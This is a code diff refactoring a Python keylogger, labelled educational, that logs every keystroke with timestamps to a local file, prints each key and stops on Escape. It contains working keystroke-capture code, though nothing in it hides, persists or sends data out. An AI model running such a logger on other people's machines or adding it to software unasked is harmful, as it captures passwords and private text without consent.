@@ -1,9 +1,8 @@
-from pynput import keyboard
 from datetime import datetime
 import os
 
 # Configuration
-LOG_FILE = "keylog.txt"
+LOG_FILE = os.environ.get("KEYLOG_FILE", "keylog.txt")
 
 
 def get_timestamp():
@@ -11,26 +10,28 @@ def get_timestamp():
     return datetime.now().strftime("%Y-%m-%d %H:%M:%S")
 
 
+def format_key_event(key, timestamp=None):
+    """Format a key event safely, handling dead keys where key.char is None."""
+    ts = timestamp or get_timestamp()
+    char = getattr(key, "char", None)
+    if char is not None:
+        return f"[{ts}] Key pressed: {char}\n"
+    key_name = str(key).replace("Key.", "")
+    return f"[{ts}] Special key pressed: {key_name}\n"
+
+
 def on_press(key):
     """Callback function when a key is pressed."""
-    try:
-        # Log alphanumeric keys
-        with open(LOG_FILE, "a", encoding="utf-8") as f:
-            timestamp = get_timestamp()
-            f.write(f"[{timestamp}] Key pressed: {key.char}\n")
-        print(f"Key pressed: {key.char}")
-        
-    except AttributeError:
-        # Log special keys (space, enter, shift, etc.)
-        with open(LOG_FILE, "a", encoding="utf-8") as f:
-            timestamp = get_timestamp()
-            key_name = str(key).replace("Key.", "")
-            f.write(f"[{timestamp}] Special key pressed: {key_name}\n")
-        print(f"Special key pressed: {key}")
+    entry = format_key_event(key)
+    with open(LOG_FILE, "a", encoding="utf-8") as f:
+        f.write(entry)
+    print(entry.strip())
 
 
 def on_release(key):
     """Callback function when a key is released."""
+    from pynput import keyboard
+
     # Stop listener when Escape key is pressed
     if key == keyboard.Key.esc:
         print("\n[!] Escape key pressed. Stopping keylogger...")
@@ -40,6 +41,8 @@ def on_release(key):
 
 def main():
     """Main function to start the keylogger."""
+    from pynput import keyboard
+
     print("=" * 60)
     print("       SIMPLE KEYLOGGER - EDUCATIONAL PURPOSE ONLY")
     print("=" * 60)
